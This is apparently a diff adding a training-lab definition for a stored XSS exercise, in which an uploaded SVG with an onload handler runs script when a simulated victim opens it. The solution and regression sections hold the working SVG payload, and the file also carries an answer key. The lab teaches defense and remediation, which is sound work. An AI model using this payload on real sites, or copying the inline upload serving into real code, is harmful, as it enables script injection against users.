@@ -1,0 +1,89 @@
+id: context-svg-document
+order: 18
+title: Stored XSS in a shared SVG document
+category: context
+difficulty: intermediate
+summary: Uploaded files are served inline from the application origin, and SVG is an XML document that can contain script.
+description: |
+  The **Files** area lets everyone share images, documents and vector graphics.
+  Clicking *Open* shows the file in the browser. SVG logos are common in the
+  Brand Assets folder.
+
+  Share a file that runs script when **Priya Shah** opens the newest file in Files.
+application:
+  feature: Files — upload and open
+  route: /files/[fileId]/raw
+  method: POST /files (store) / GET /files/:id/raw (render)
+vulnerable_input:
+  source: Uploaded file content (files.content) with an .svg name
+  name: file
+output_context: SVG (XML) document rendered as a top-level page on the app origin
+sink: res.type('image/svg+xml').send(body) with Content-Disposition inline
+cwe:
+  primary: CWE-79
+  related:
+    - id: CWE-434
+      name: Unrestricted Upload of File with Dangerous Type
+    - id: CWE-1336
+      name: Improper Neutralization of Special Elements Used in a Template Engine (active document types)
+learning_objectives:
+  - Understand that SVG is an active document type when navigated to directly.
+  - Contrast <img src="file.svg"> (no script) with opening the file itself.
+  - Serve user content with attachment disposition, a sandbox CSP or a separate origin.
+prerequisites:
+  - Basic SVG/XML syntax.
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: An alert() dialog opens on /files/<id>/raw after Priya opens your file.
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/files/[^/]+/raw$
+  victim_steps:
+    - login: victim
+    - goto: /files
+    - waitFor: '[data-open-file]'
+    - click: '[data-open-file]'
+    - wait: 1500
+reset:
+  procedure: Select "Reset lab" (or ./nexa-lab reset context-svg-document). Uploaded files are removed with the database.
+  control_api: 'POST /control/activate {"labId": "context-svg-document", "profile": "vulnerable"}'
+implementation:
+  files:
+    - services/app/src/routes/files.js
+  region: lab:context-svg-document
+  vulnerable: Every file is returned inline with its stored content type.
+  secure: "Content-Security-Policy: sandbox for user content; active types (SVG/HTML/XML) are served as attachments."
+  secure_reference: services/app/src/routes/files.js (#region lab:context-svg-document)
+  data_flow:
+    - 'Source: multipart upload (POST /files) with .svg extension → image/svg+xml'
+    - 'Storage: files.content'
+    - 'Sink: GET /files/:id/raw served inline on the NexaConnect origin'
+    - 'Execution: SVG onload/script runs when the document is opened directly'
+  root_cause: User-controlled active content was served same-origin and inline.
+  remediation: >-
+    Serve user uploads from a separate sandbox origin, or with Content-Disposition:
+    attachment plus "Content-Security-Policy: sandbox" and X-Content-Type-Options: nosniff.
+hints:
+  - Upload a normal SVG and click Open. What is the URL and content type?
+  - SVG elements support event handlers such as onload.
+solution:
+  payload: '<svg xmlns="http://www.w3.org/2000/svg" onload="alert(document.domain)"><rect width="120" height="120" fill="#0f766e"/></svg>'
+  walkthrough: |
+    1. Save the payload as `brand-mark-v5.svg`.
+    2. In **Files → Upload file**, upload it to *Brand Assets*.
+    3. Click *Open*: the SVG is rendered as a document on the app origin and the alert fires.
+    4. Run the victim simulation: Priya opens the newest file.
+regression:
+  attacker_steps:
+    - login: attacker
+    - goto: /files
+    - click: '[data-action="open-upload"]'
+    - upload:
+        selector: '#upload-file'
+        name: brand-mark-v5.svg
+        mimeType: image/svg+xml
+        content: '<svg xmlns="http://www.w3.org/2000/svg" onload="alert(document.domain)"><rect width="120" height="120" fill="#0f766e"/></svg>'
+    - clickAndWait: '#upload-submit'
